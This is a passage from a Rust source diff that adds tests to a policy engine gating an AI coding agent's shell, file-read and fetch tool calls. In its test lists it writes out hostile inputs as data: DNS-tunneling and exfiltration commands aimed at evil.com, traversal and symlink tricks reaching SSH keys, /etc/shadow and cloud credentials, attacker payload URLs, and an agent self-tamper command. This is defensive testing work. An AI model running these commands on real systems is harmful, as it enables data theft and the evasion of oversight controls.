+        pol.repo_profiles.remove(&k);
+        removed += 1;
+    }
+
+    let before_cmds = pol.allow_commands.len();
+    pol.allow_commands
+        .retain(|c| is_valid_learnable_command_prefix(c));
+    removed += before_cmds.saturating_sub(pol.allow_commands.len());
+
+    let before_hosts = pol.allowed_hosts.len();
+    pol.allowed_hosts
+        .retain(|h| is_valid_host_or_url_prefix(h) && !is_bogus_review_host(h));
+    removed += before_hosts.saturating_sub(pol.allowed_hosts.len());
+
+    let mut empty_repos = Vec::new();
+    for (k, rp) in &mut pol.repo_profiles {
+        let b_cmd = rp.allow_commands.len();
+        rp.allow_commands
+            .retain(|c| is_valid_learnable_command_prefix(c));
+        removed += b_cmd.saturating_sub(rp.allow_commands.len());
+
+        let b_host = rp.allowed_hosts.len();
+        rp.allowed_hosts
+            .retain(|h| is_valid_host_or_url_prefix(h) && !is_bogus_review_host(h));
+        removed += b_host.saturating_sub(rp.allowed_hosts.len());
+
+        if repo_profile_is_empty(rp) {
+            empty_repos.push(k.clone());
+        }
+    }
+    for k in empty_repos {
+        pol.repo_profiles.remove(&k);
+    }
+
+    removed
+}
+
 pub fn is_opencode_untainted_taintd_deferrable_ask(
     state: &SessionState,
     inv: &ToolInvocation,
     policy: &Policy,
 ) -> bool {
     let eff = policy.effective_for_cwd_and_skills(inv.cwd.as_deref(), &state.active_skill_list());
-    if eff.effective_mode() != PolicyMode::Taintd || eff.strict_shell || eff.non_interactive {
+    if !eff.effective_mode().allows_inline_learn()
+        || eff.effective_strict_shell()
+        || eff.effective_non_interactive()
+    {
         return false;
     }
     if state.tainted
@@ -16280,14 +22954,28 @@ mod tests {
         }
         let pol = Policy::default();
         let ok = format!("{root}/-home-u-proj/0b1c-sess/tasks/bx12.output");
-        let private = fs::metadata(&root).unwrap().permissions().mode() & 0o077 == 0;
+        let ok_scratch = format!("{root}/-home-u-proj/0b1c-sess/scratchpad/relay/spec.md");
+        let private = {
+            use std::os::unix::fs::MetadataExt;
+            let m = fs::metadata(&root).unwrap();
+            m.uid() == uid
+                && (m.mode() & 0o002) == 0
+                && ((m.mode() & 0o020) == 0 || m.gid() == uid)
+        };
         assert_eq!(!matches_untrusted_path(&ok, None, &pol), private, "{ok}");
+        assert_eq!(
+            !matches_untrusted_path(&ok_scratch, None, &pol),
+            private,
+            "{ok_scratch}"
+        );
         for bad in [
             format!("/tmp/claude-{}/p/s/tasks/x.output", uid + 1),
+            format!("/tmp/claude-{}/p/s/scratchpad/spec.md", uid + 1),
             format!("{root}/p/s/tasks/../../../../etc/evil.output"),
+            format!("{root}/p/s/scratchpad/../../../../tmp/evil.md"),
             format!("{root}/p/s/tasks/sub/x.output"),
             format!("{root}/p/s/tasks/x.txt"),
-            format!("{root}/p/s/scratchpad/download.html"),
+            format!("{root}/p/s/downloads/download.html"),
             format!("{root}/p/../s/tasks/x.output"),
             "/tmp/evil/tasks/x.output".to_string(),
             "/tmp/opencode/dl.html".to_string(),
@@ -17483,10 +24171,24 @@ mod tests {
         );
         save_policy(&local, &written).unwrap();
 
-        let eff = load_policy(&local).unwrap();
-        assert!(eff.strict_shell, "fleet strict_shell must hold");
-        assert!(!eff.audit_only, "local audit_only must not switch off fleet enforcement");
-        assert!(!eff.ask_on_git_push, "fleet deny-on-push must hold");
+        // 1. Unlocked workstation (`lock_local_policy: false`): merges fleet `allowed_hosts` additively
+        //    while respecting local `policy.json` mode/boolean switches.
+        let eff_unlocked = load_policy(&local).unwrap();
+        assert!(eff_unlocked.audit_only);
+        assert!(eff_unlocked.allowed_hosts.contains(&"internal.example".to_string()));
+
+        // 2. Scoped work-zone (`managed_paths`) or `lock_local_policy: true`: fleet floor holds strictly!
+        fs::write(
+            fleet_policy_path_for(&local),
+            r#"{"strict_shell":true,"audit_only":false,"ask_on_git_push":false,"managed_paths":["/work/**"]}"#,
+        )
+        .unwrap();
+        let eff = load_policy_for_context(&local, Some("/work/proj"), None, false)
+            .unwrap()
+            .policy;
+        assert!(eff.strict_shell, "fleet strict_shell must hold in managed zone");
+        assert!(!eff.audit_only, "local audit_only must not switch off fleet enforcement in managed zone");
+        assert!(!eff.ask_on_git_push, "fleet deny-on-push must hold in managed zone");
         assert!(eff.allowed_hosts.contains(&"internal.example".to_string()));
         assert!(eff.effective_for_cwd(Some("/work/proj")).strict_shell);
         let _ = fs::remove_dir_all(&dir);
@@ -17939,26 +24641,26 @@ mod tests {
         fleet_enforce.set_mode(PolicyMode::Enforce);
         let mut local_confirm = Policy::default();
         local_confirm.set_mode(PolicyMode::Confirm);
-        apply_fleet_floor(&mut local_confirm, &fleet_enforce);
+        apply_fleet_floor(&mut local_confirm, &fleet_enforce, false, None, None);
         assert_eq!(local_confirm.effective_mode(), PolicyMode::Enforce);
 
         let mut fleet_guard = Policy::default();
         fleet_guard.set_mode(PolicyMode::Guard);
         let mut local_audit = Policy::default();
         local_audit.set_mode(PolicyMode::Audit);
-        apply_fleet_floor(&mut local_audit, &fleet_guard);
+        apply_fleet_floor(&mut local_audit, &fleet_guard, false, None, None);
         assert_eq!(local_audit.effective_mode(), PolicyMode::Guard);
 
         let mut local_enforce = Policy::default();
         local_enforce.set_mode(PolicyMode::Enforce);
-        apply_fleet_floor(&mut local_enforce, &fleet_guard);
+        apply_fleet_floor(&mut local_enforce, &fleet_guard, false, None, None);
         assert_eq!(local_enforce.effective_mode(), PolicyMode::Enforce);
 
         let mut fleet_confirm = Policy::default();
         fleet_confirm.set_mode(PolicyMode::Confirm);
         let mut local_audit2 = Policy::default();
         local_audit2.set_mode(PolicyMode::Audit);
-        apply_fleet_floor(&mut local_audit2, &fleet_confirm);
+        apply_fleet_floor(&mut local_audit2, &fleet_confirm, false, None, None);
         assert_eq!(local_audit2.effective_mode(), PolicyMode::Confirm);
     }
 
@@ -17984,8 +24686,15 @@ mod tests {
             .any(|c| c.eq_ignore_ascii_case("ansible-playbook")));
 
         let fleet = Policy::default();
+        let mut merged_implicit = pol.clone();
+        apply_fleet_floor(&mut merged_implicit, &fleet, false, None, None);
+        assert_eq!(
+            merged_implicit.repo_profiles["/work/ansible"].skip_ask_commands,
+            vec!["ansible-playbook".to_string()]
+        );
+
         let mut merged = pol.clone();
-        apply_fleet_floor(&mut merged, &fleet);
+        apply_fleet_floor(&mut merged, &fleet, true, None, None);
         assert!(merged.repo_profiles["/work/ansible"]
             .skip_ask_commands
             .is_empty());
@@ -18120,21 +24829,21 @@ EOF"#;
         };
 
         let dec = fetch(
-            "https://raw.githubusercontent.com/ethersphere/bee/master/README.md",
+            "https://raw.githubusercontent.com/acme-org/bee/master/README.md",
             &policy,
         );
         assert_eq!(dec.verdict, Verdict::Deny);
         assert_eq!(
             dec.target_host.as_deref(),
-            Some("raw.githubusercontent.com/ethersphere/bee/")
+            Some("raw.githubusercontent.com/acme-org/bee/")
         );
 
         policy
             .allowed_hosts
-            .push("raw.githubusercontent.com/ethersphere/bee/".into());
+            .push("raw.githubusercontent.com/acme-org/bee/".into());
         assert_eq!(
             fetch(
-                "https://raw.githubusercontent.com/ethersphere/bee/master/README.md",
+                "https://raw.githubusercontent.com/acme-org/bee/master/README.md",
                 &policy
             )
             .verdict,
@@ -18143,9 +24852,9 @@ EOF"#;
 
         for blocked_url in [
             "https://raw.githubusercontent.com/attacker/evil/main/payload.sh",
-            "https://raw.githubusercontent.com/ethersphere/bee-evil/main/x",
-            "https://raw.githubusercontent.com/ethersphere/bee/../../attacker/evil/main/x",
-            "https://raw.githubusercontent.com/ethersphere/bee/%2e%2e/evil/main/x",
+            "https://raw.githubusercontent.com/acme-org/bee-evil/main/x",
+            "https://raw.githubusercontent.com/acme-org/bee/../../attacker/evil/main/x",
+            "https://raw.githubusercontent.com/acme-org/bee/%2e%2e/evil/main/x",
         ] {
             assert_eq!(
                 fetch(blocked_url, &policy).verdict,
@@ -18209,7 +24918,7 @@ EOF"#;
         let scratch_cmd = r#"S=/tmp/claude-1000/-home-u-src-app/7ef6bddc/scratchpad/pq.sh
 date -u
 now=$(date +%s); start=$(date -u -d '2026-12-07 18:00' +%s)
-$S 'node_filesystem_avail_bytes{instance="sf-het1k8n4"}' range $start $now 600 | jq -r '.data.result[0].values[]' | paste - - - | column -t"#;
+$S 'node_filesystem_avail_bytes{instance="node-1"}' range $start $now 600 | jq -r '.data.result[0].values[]' | paste - - - | column -t"#;
         assert_eq!(run_guard(scratch_cmd).verdict, Verdict::Allow);
         assert_eq!(run_tainted(scratch_cmd).verdict, Verdict::Allow);
 
@@ -18218,7 +24927,7 @@ $S 'node_filesystem_avail_bytes{instance="sf-het1k8n4"}' range $start $now 600 |
             Verdict::Allow
         );
         let nested_k_readonly = r####"S=/tmp/claude-1000/scratchpad; mkdir -p "$S"
-K="kubectl --context proxy.ethswarm.org-swarm1"
+K="kubectl --context proxy.example.org-cluster1"
 rpc() { # pod method params
   printf '{"jsonrpc":"2.0","id":1,"method":"%s","params":%s}' "$2" "$3" > "$S/body.json"
   $K get --raw "/api/v1/namespaces/default/pods/$1:8546/proxy/health" 2>&1
@@ -18533,7 +25242,7 @@ done"####;
         assert!(is_valid_host("198.51.100.10"));
         assert!(is_valid_host("127.0.0.1"));
         assert!(is_valid_host("bee-1.fairdatasociety.org"));
-        assert!(is_valid_host("gateway.ethswarm.org"));
+        assert!(is_valid_host("gateway.example.org"));
         assert!(is_valid_host("buildhost"));
         assert!(is_valid_host("localhost"));
 
@@ -18557,12 +25266,29 @@ done"####;
         };
         let mut strict_git_pol = Policy {
             ask_on_git_push: false,
+            non_interactive: true,
             ..Policy::default()
         };
         strict_git_pol.allowed_hosts.clear();
         let git_dec = evaluate_pre_tool(&tainted_state, &git_push_inv, &strict_git_pol);
         assert_eq!(git_dec.verdict, Verdict::Deny);
         assert_eq!(git_dec.target_host, None);
+
+        let interactive_no_prompt_pol = Policy {
+            mode: Some(PolicyMode::Taintd),
+            ask_on_git_push: false,
+            ..Policy::default()
+        };
+        assert_eq!(
+            evaluate_pre_tool_supervised(&clean_state, &git_push_inv, &interactive_no_prompt_pol, true).verdict,
+            Verdict::Allow,
+            "ask_on_git_push:false must allow git push / gh pr without nagging in clean taintd sessions"
+        );
+        assert_eq!(
+            evaluate_pre_tool_supervised(&tainted_state, &git_push_inv, &interactive_no_prompt_pol, true).verdict,
+            Verdict::Allow,
+            "ask_on_git_push:false turns off ask_commands prompts in tainted interactive sessions too"
+        );
 
         for safe_cmd in [
             r#"ssh -o BatchMode=yes buildhost "ls -la ~/taintd-cloud ~/src 2>&1 || true; cat ~/.config/systemd/user/taintd-cloud.service""#,
@@ -19511,6 +26237,695 @@ done"####;
             )
             .verdict,
             Verdict::Deny
+        );
+    }
+
+    #[test]
+    fn allowed_credential_paths_exempt_false_positives_without_weakening_host_secrets() {
+        let dir = std::env::temp_dir().join(format!(
+            "agent-taint-exempt-cred-{}",
+            std::process::id()
+        ));
+        let repo = dir.join("app");
+        let cfg_dir = repo.join("config");
+        let fake_ssh = dir.join(".ssh");
+        let outside_dir = dir.join("outside-secrets");
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&cfg_dir).unwrap();
+        fs::create_dir_all(&fake_ssh).unwrap();
+        fs::create_dir_all(&outside_dir).unwrap();
+        fs::write(cfg_dir.join("public.key"), "public-verify-key\n").unwrap();
+        fs::write(repo.join(".env.ci"), "MODE=test\n").unwrap();
+        fs::write(repo.join(".env.production"), "REAL_SECRET=1\n").unwrap();
+        fs::write(fake_ssh.join("id_ed25519"), "PRIVATE\n").unwrap();
+        fs::write(outside_dir.join("server.key"), "OUTSIDE_KEY\n").unwrap();
+        fs::write(outside_dir.join(".env.ci"), "OUTSIDE_ENV=1\n").unwrap();
+
+        #[cfg(unix)]
+        {
+            std::os::unix::fs::symlink(fake_ssh.join("id_ed25519"), cfg_dir.join("escaped.key"))
+                .unwrap();
+            std::os::unix::fs::symlink(&outside_dir, repo.join("linked_cfg")).unwrap();
+            std::os::unix::fs::symlink(outside_dir.join(".env.ci"), repo.join("sub_env_link"))
+                .unwrap();
+        }
+
+        // Validator rejects catch-alls, traversal, and host credential stores.
+        for bad in [
+            "",
+            "*",
+            "**",
+            "/*",
+            "~/*",
+            ".env",
+            ".env*",
+            "*.key",
+            "*.pem",
+            "*secret*",
+            "../config/public.key",
+            "~/.ssh/id_ed25519",
+            "/home/alice/.aws/credentials",
+            "/proc/self/environ",
+            "/etc/shadow",
+            "~/.config/agent-taint/device.key",
+        ] {
+            assert!(
+                validate_allowed_credential_path(bad).is_err(),
+                "expected `{bad}` to be rejected"
+            );
+        }
+        for good in [
+            ".env.ci",
+            "public.key",
+            "*.pub.key",
+            "config/public.key",
+            "config/*.key",
+            "**/fixtures/*secret*.json",
+        ] {
+            assert!(
+                validate_allowed_credential_path(good).is_ok(),
+                "expected `{good}` to be accepted"
+            );
+        }
+
+        let repo_str = repo.to_string_lossy().into_owned();
+        let mut pol = Policy::default();
+        pol.set_mode(PolicyMode::Taintd);
+        pol.allowed_credential_paths = vec![".env.ci".into()];
+        pol.repo_profiles.insert(
+            repo_str.clone(),
+            RepoProfile {
+                allowed_credential_paths: vec!["config/*.key".into(), "linked_cfg/*.key".into()],
+                ..Default::default()
+            },
+        );
+
+        let clean = SessionState {
+            session_id: "s-clean".into(),
+            ..Default::default()
+        };
+        let tainted = SessionState {
+            session_id: "s-taint".into(),
+            tainted: true,
+            ..Default::default()
+        };
+
+        // Exempted repo subpath (`config/public.key`) & filename (`.env.ci`) pass in both clean taintd & tainted sessions
+        // and do NOT flip `secrets_accessed`.
+        for st in [&clean, &tainted] {
+            let inv_key = ToolInvocation {
+                tool_name: "Read".into(),
+                args: json!({"file_path": "config/public.key"}),
+                cwd: Some(repo_str.clone()),
+            };
+            assert_eq!(evaluate_pre_tool(st, &inv_key, &pol).verdict, Verdict::Allow);
+            assert!(classify_secret_access(&inv_key, &pol).is_none());
+
+            let inv_env = ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": "cat .env.ci"}),
+                cwd: Some(repo_str.clone()),
+            };
+            assert_eq!(evaluate_pre_tool(st, &inv_env, &pol).verdict, Verdict::Allow);
+            assert!(classify_secret_access(&inv_env, &pol).is_none());
+        }
+
+        // Non-exempted `.env.production` remains blocked and still classifies as secret access.
+        let inv_prod = ToolInvocation {
+            tool_name: "Read".into(),
+            args: json!({"file_path": ".env.production"}),
+            cwd: Some(repo_str.clone()),
+        };
+        assert_eq!(evaluate_pre_tool(&clean, &inv_prod, &pol).verdict, Verdict::Deny);
+        assert!(classify_secret_access(&inv_prod, &pol).is_some());
+
+        // Symlink `config/escaped.key -> .../.ssh/id_ed25519` AND ancestor-dir symlink
+        // `linked_cfg -> ../outside-secrets` (`linked_cfg/server.key`) stay HARD-BLOCKED.
+        #[cfg(unix)]
+        {
+            let inv_sym = ToolInvocation {
+                tool_name: "Read".into(),
+                args: json!({"file_path": "config/escaped.key"}),
+                cwd: Some(repo_str.clone()),
+            };
+            assert_eq!(evaluate_pre_tool(&clean, &inv_sym, &pol).verdict, Verdict::Deny);
+            assert!(classify_secret_access(&inv_sym, &pol).is_some());
+
+            let inv_dir_sym = ToolInvocation {
+                tool_name: "Read".into(),
+                args: json!({"file_path": "linked_cfg/server.key"}),
+                cwd: Some(repo_str.clone()),
+            };
+            assert_eq!(
+                evaluate_pre_tool(&clean, &inv_dir_sym, &pol).verdict,
+                Verdict::Deny
+            );
+            assert!(classify_secret_access(&inv_dir_sym, &pol).is_some());
+
+            // Same-basename symlink inside repo pointing to an outside `.env.ci` also stays blocked.
+            fs::remove_file(repo.join(".env.ci")).unwrap();
+            std::os::unix::fs::symlink(outside_dir.join(".env.ci"), repo.join(".env.ci")).unwrap();
+            let inv_same_base = ToolInvocation {
+                tool_name: "Read".into(),
+                args: json!({"file_path": ".env.ci"}),
+                cwd: Some(repo_str.clone()),
+            };
+            assert_eq!(
+                evaluate_pre_tool(&clean, &inv_same_base, &pol).verdict,
+                Verdict::Deny
+            );
+            assert!(classify_secret_access(&inv_same_base, &pol).is_some());
+        }
+
+        // Agent self-tamper check blocks running `agent-taint allow-secret add ...` via Bash.
+        let mut enforce_pol = Policy::default();
+        enforce_pol.set_mode(PolicyMode::Enforce);
+        let self_tamper = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "agent-taint allow-secret add config/public.key"}),
+            cwd: Some(repo_str),
+        };
+        assert_eq!(
+            evaluate_pre_tool(&clean, &self_tamper, &enforce_pol).verdict,
+            Verdict::Ask
+        );
+        assert_eq!(
+            evaluate_pre_tool(&tainted, &self_tamper, &enforce_pol).verdict,
+            Verdict::Deny
+        );
+
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn system_shared_libraries_with_secret_or_credential_in_soname_are_not_credential_files() {
+        let pol = Policy::default();
+        for sys_lib in [
+            "/usr/lib64/libsamba-credentials.so.1.0.0",
+            "/usr/lib64/samba/libsamba-credentials.so.1",
+            "/lib64/libsamba-credentials.so.1",
+            "/usr/lib64/samba/libsecrets3-private-samba.so",
+            "/usr/lib64/libsecret-1.so.0",
+            "/usr/lib/x86_64-linux-gnu/libsecret-1.so.0.0.0",
+            "/usr/lib64/girepository-1.0/Secret-1.typelib",
+            "/System/Library/PrivateFrameworks/CoreCredentials.dylib",
+        ] {
+            assert!(
+                matches_credential_path(sys_lib, Some("/home/u/repo"), &pol).is_none(),
+                "expected OS shared library `{sys_lib}` not to be flagged as a credential file"
+            );
+        }
+
+        // Non-system `.so` paths, traversal paths, non-library files under `/usr/lib*`, and real
+        // credential configs must still be blocked.
+        for blocked in [
+            "/tmp/libsamba-credentials.so.1",
+            "/home/u/repo/libsamba-credentials.so.1",
+            "./libsamba-credentials.so",
+            "/usr/local/lib/libsecret-custom.so.1",
+            "/usr/lib64/../../home/u/credentials.so.1",
+            "/usr/lib64/samba/credentials.conf",
+            "/usr/lib64/libsamba-credentials.so.json",
+            "/home/u/app/config/service_credentials.cfg",
+        ] {
+            assert!(
+                matches_credential_path(blocked, Some("/home/u/repo"), &pol).is_some(),
+                "expected `{blocked}` to remain classified as a credential path"
+            );
+        }
+
+        // Sweep real installed OS shared libraries in `/usr/lib64` & `/usr/lib` so no distro
+        // `.so` SONAME (`libsamba-credentials.so*`, `libsecret-1.so*`, etc.) ever false-positives.
+        let mut checked_real_libs = 0usize;
+        for sys_dir in ["/usr/lib64", "/usr/lib", "/usr/lib64/samba"] {
+            let Ok(entries) = fs::read_dir(sys_dir) else {
+                continue;
+            };
+            for entry in entries.flatten().take(1500) {
+                let p = entry.path();
+                let Some(name) = p.file_name().and_then(|s| s.to_str()) else {
+                    continue;
+                };
+                if !is_shared_library_filename(&name.to_ascii_lowercase()) {
+                    continue;
+                }
+                if fs::metadata(&p).is_ok_and(|m| m.is_file()) {
+                    let s = p.to_string_lossy();
+                    assert!(
+                        matches_credential_path(&s, Some("/home/u/repo"), &pol).is_none(),
+                        "real host shared library `{s}` false-positived as a credential file"
+                    );
+                    checked_real_libs += 1;
+                }
+            }
+        }
+        #[cfg(target_os = "linux")]
+        assert!(
+            checked_real_libs > 0,
+            "expected to validate real Linux `/usr/lib*` shared libraries"
+        );
+    }
+
+    #[test]
+    fn dns_tools_allow_single_label_and_type_first_while_blocking_tunneling_evasions() {
+        let mut pol = Policy::default();
+        pol.set_mode(PolicyMode::Enforce);
+        pol.allowed_hosts.push("*.example.org".into());
+        pol.allowed_hosts.push("exact-only.org".into());
+
+        let tainted = SessionState {
+            session_id: "s-dns-taint".into(),
+            tainted: true,
+            ..Default::default()
+        };
+
+        // 1. Safe single-label lookups & type-before-domain syntax are allowed without allow-host.
+        for ok_cmd in [
+            "dig wg-node1",
+            "dig +short wg-node1",
+            "dig +short A wg-node1",
+            "dig IN AAAA wg-node1",
+            "dig TXT projects.stage.example.org",
+            "dig IN MX api.example.org",
+            "dig +domain=stage.example.org wg-node1",
+            "host wg-node1",
+            "nslookup wg-node1",
+            "nslookup -type=A wg-node1",
+            "drill TXT projects.stage.example.org",
+            "kdig A wg-node1",
+            "getent hosts wg-node1",
+            "getent ahosts wg-node1",
+            "resolvectl query wg-node1",
+            "ping -c 1 wg-node1",
+        ] {
+            let inv = ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": ok_cmd}),
+                cwd: None,
+            };
+            let dec = evaluate_pre_tool(&tainted, &inv, &pol);
+            assert_eq!(
+                dec.verdict,
+                Verdict::Allow,
+                "expected Allow for `{ok_cmd}`, got {:?} ({:?})",
+                dec.verdict,
+                dec.reason
+            );
+        }
+
+        // 2. Tunneling & exfiltration evasions remain hard-blocked.
+        for (bad_cmd, expected_target) in [
+            // Multi-label QNAME tunneling
+            ("dig leak.evil.com", Some("leak.evil.com")),
+            ("dig TXT leak.evil.com", Some("leak.evil.com")),
+            // Custom nameserver `@server` or 2nd positional server arg
+            ("dig @evil.ns wg-node1", Some("evil.ns")),
+            ("dig @wg-node1 api.example.org", Some("wg-node1")),
+            ("host wg-node1 evil.ns", Some("evil.ns")),
+            ("nslookup wg-node1 evil.ns", Some("evil.ns")),
+            ("nslookup - api.example.org", None),
+            // `+domain=` / `-domain=` / `-srchlist=` suffix injection
+            ("dig +domain=evil.com wg-node1", Some("evil.com")),
+            ("dig +dom=evil.com +search wg-node1", Some("evil.com")),
+            (
+                "dig +search +ndots=5 +domain=evil.com projects.stage.example.org",
+                Some("evil.com"),
+            ),
+            // Subdomain tunneling under an exact-only (non-wildcard) allowed host
+            (
+                "dig +domain=exact-only.org wg-node1",
+                Some("wg-node1.exact-only.org"),
+            ),
+            ("nslookup -domain=evil.com wg-node1", Some("evil.com")),
+            (
+                "nslookup -srchlist=stage.example.org/evil.com wg-node1",
+                Some("evil.com"),
+            ),
+            // `+trace` direct iterative queries & `whois` public TCP:43 queries
+            ("dig +trace wg-node1", None),
+            ("whois wg-node1", Some("wg-node1")),
+            // Hex IPv4 `inet_aton` literal (`93.184.216.34`) & ICMP `-p` payload padding
+            ("ping -c 1 0x5db8d822", Some("0x5db8d822")),
+            ("getent ahosts 0x5db8d822", Some("0x5db8d822")),
+            ("ping -c 1 -p deadbeef wg-node1", Some("wg-node1")),
+            ("ping -c1 -pdeadbeef wg-node1", Some("wg-node1")),
+            // `libresolv` / NSS environment overrides
+            ("LOCALDOMAIN=evil.com host wg-node1", None),
+            ("RES_OPTIONS=ndots:5 dig +search api.example.org", None),
+            ("HOSTALIASES=/tmp/aliases getent hosts wg-node1", None),
+            ("export LOCALDOMAIN=evil.com; dig +search wg-node1", None),
+            ("LOCALDOMAIN=evil.com curl https://exact-only.org", None),
+        ] {
+            let inv = ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": bad_cmd}),
+                cwd: None,
+            };
+            let dec = evaluate_pre_tool(&tainted, &inv, &pol);
+            assert_eq!(
+                dec.verdict,
+                Verdict::Deny,
+                "expected Deny for `{bad_cmd}`, got {:?}",
+                dec.verdict
+            );
+            if let Some(exp) = expected_target {
+                assert_eq!(
+                    dec.target_host.as_deref(),
+                    Some(exp),
+                    "unexpected target_host for `{bad_cmd}`"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn fleet_allow_commands_adds_to_defaults_and_overrides_ask_commands() {
+        let dir = std::env::temp_dir().join(format!(
+            "agent-taint-fleet-additive-cmds-{}",
+            std::process::id()
+        ));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let local_path = dir.join("policy.json");
+        let fleet_path = fleet_policy_path_for(&local_path);
+        fs::write(
+            &fleet_path,
+            serde_json::to_vec_pretty(&json!({
+                "mode": "taintd",
+                "ask_on_git_push": false,
+                "allowed_hosts": ["api.github.com"],
+                "allow_commands": ["gh pr review"]
+            }))
+            .unwrap(),
+        )
+        .unwrap();
+
+        let pol = load_policy(&local_path).unwrap();
+        assert!(!pol.ask_on_git_push);
+        assert!(
+            pol.allow_commands.iter().any(|c| c == "git status"),
+            "cloud allow_commands must preserve built-in safe defaults"
+        );
+        assert!(
+            pol.allowed_hosts.iter().any(|h| h == "localhost"),
+            "cloud allowed_hosts must preserve loopback defaults"
+        );
+
+        let clean = SessionState::default();
+        let tainted = SessionState {
+            session_id: "s-pr-taint".into(),
+            tainted: true,
+            ..Default::default()
+        };
+        let review = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "gh pr review 42 -R acme/app --approve -b LGTM"}),
+            cwd: None,
+        };
+        let merge = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "gh pr merge 42 -R acme/app"}),
+            cwd: None,
+        };
+
+        assert_eq!(
+            evaluate_pre_tool_supervised(&clean, &review, &pol, true).verdict,
+            Verdict::Allow
+        );
+        assert_eq!(
+            evaluate_pre_tool_supervised(&tainted, &review, &pol, true).verdict,
+            Verdict::Allow,
+            "explicit allow_commands entry must override ask_commands even when tainted"
+        );
+        assert_eq!(
+            evaluate_pre_tool_supervised(&clean, &merge, &pol, true).verdict,
+            Verdict::Allow,
+            "ask_on_git_push:false must not nag in clean taintd sessions"
+        );
+        assert_eq!(
+            evaluate_pre_tool_supervised(&tainted, &merge, &pol, true).verdict,
+            Verdict::Allow,
+            "ask_on_git_push:false turns off ask_commands prompts even when tainted"
+        );
+        let mut pol_with_prompt = pol.clone();
+        pol_with_prompt.ask_on_git_push = true;
+        assert_eq!(
+            evaluate_pre_tool_supervised(&tainted, &review, &pol_with_prompt, true).verdict,
+            Verdict::Allow,
+            "explicit allow_commands entry overrides ask_commands even when ask_on_git_push:true"
+        );
+        assert_eq!(
+            evaluate_pre_tool_supervised(&tainted, &merge, &pol_with_prompt, true).verdict,
+            Verdict::Ask,
+            "unlisted ask_commands ask when ask_on_git_push:true"
+        );
+
+        for gh_ok in [
+            "gh pr comment 42 -R acme/app -b 'question on release'",
+            "gh api graphql -f query='query{repository(owner:\"acme\",name:\"app\"){pullRequest(number:42){title}}}'",
+            "gh api -X GET search/issues -f q='repo:acme/app'",
+            "gh api repos/acme/.github/compare/main...feat/x",
+            "git clone --depth 1 https://github.com/acme/app.git /tmp/app",
+            "curl -sfL https://patch-diff.githubusercontent.com/raw/acme/app/pull/42.diff",
+        ] {
+            let inv = ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": gh_ok}),
+                cwd: None,
+            };
+            assert_eq!(
+                evaluate_pre_tool_supervised(&tainted, &inv, &pol, true).verdict,
+                Verdict::Allow,
+                "expected `{gh_ok}` to be allowed when api.github.com is allowlisted and ask_on_git_push:false"
+            );
+        }
+
+        let gql_mut = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "gh api graphql -f query='mutation{addComment(input:{subjectId:\"1\",body:\"x\"}){clientMutationId}}'"}),
+            cwd: None,
+        };
+        assert_eq!(
+            evaluate_pre_tool_supervised(&tainted, &gql_mut, &pol_with_prompt, true).verdict,
+            Verdict::Ask,
+            "GraphQL mutation must require confirmation when ask_on_git_push:true"
+        );
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn pre_tool_and_runtime_execve_parity_matrix_plus_ca_bytecode_and_loopback_taint() {
+        let cases: &[(&str, &str, &[&str])] = &[
+            (
+                "gh pr review 42 -R acme/app --approve -b 'LGTM'",
+                "/usr/bin/gh",
+                &["gh", "pr", "review", "42", "-R", "acme/app", "--approve", "-b", "LGTM"],
+            ),
+            (
+                "gh pr comment 42 -R acme/app -b 'checked'",
+                "/usr/bin/gh",
+                &["gh", "pr", "comment", "42", "-R", "acme/app", "-b", "checked"],
+            ),
+            (
+                "gh pr checks 42 -R acme/app",
+                "/usr/bin/gh",
+                &["gh", "pr", "checks", "42", "-R", "acme/app"],
+            ),
+            (
+                "gh pr view 42 -R acme/app --json title,reviewDecision",
+                "/usr/bin/gh",
+                &["gh", "pr", "view", "42", "-R", "acme/app", "--json", "title,reviewDecision"],
+            ),
+            (
+                "gh auth status",
+                "/usr/bin/gh",
+                &["gh", "auth", "status"],
+            ),
+            (
+                "gh api repos/acme/app/pulls/42/reviews",
+                "/usr/bin/gh",
+                &["gh", "api", "repos/acme/app/pulls/42/reviews"],
+            ),
+            (
+                "git status -sb",
+                "/usr/bin/git",
+                &["git", "status", "-sb"],
+            ),
+            (
+                "git commit -S -m 'fix: race condition'",
+                "/usr/bin/git",
+                &["git", "commit", "-S", "-m", "fix: race condition"],
+            ),
+            (
+                "git push origin feat/fix",
+                "/usr/bin/git",
+                &["git", "push", "origin", "feat/fix"],
+            ),
+            (
+                "ssh -o ConnectTimeout=10 -p 2222 ops@192.0.2.10 'journalctl -b 0 -n 20'",
+                "/usr/bin/ssh",
+                &["ssh", "-o", "ConnectTimeout=10", "-p", "2222", "ops@192.0.2.10", "journalctl -b 0 -n 20"],
+            ),
+            (
+                "ps -u ops -o pid,etime,pcpu,cmd",
+                "/usr/bin/ps",
+                &["ps", "-u", "ops", "-o", "pid,etime,pcpu,cmd"],
+            ),
+            (
+                "pgrep -f worker",
+                "/usr/bin/pgrep",
+                &["pgrep", "-f", "worker"],
+            ),
+            (
+                "ffmpeg -version",
+                "/usr/bin/ffmpeg",
+                &["ffmpeg", "-version"],
+            ),
+        ];
+
+        let clean_state = SessionState {
+            session_id: "matrix-clean".into(),
+            tainted: false,
+            ..Default::default()
+        };
+        let tainted_state = SessionState {
+            session_id: "matrix-tainted".into(),
+            tainted: true,
+            taint_events: vec![crate::state::TaintEvent {
+                timestamp_unix: 1,
+                tool: "WebFetch".into(),
+                reason: "web".into(),
+            }],
+            ..Default::default()
+        };
+
+        for mode in [
+            PolicyMode::Taintd,
+            PolicyMode::Enforce,
+            PolicyMode::Confirm,
+            PolicyMode::Guard,
+            PolicyMode::Audit,
+        ] {
+            for ask_push in [false, true] {
+                for strict_sh in [false, true] {
+                    let mut pol = Policy::default();
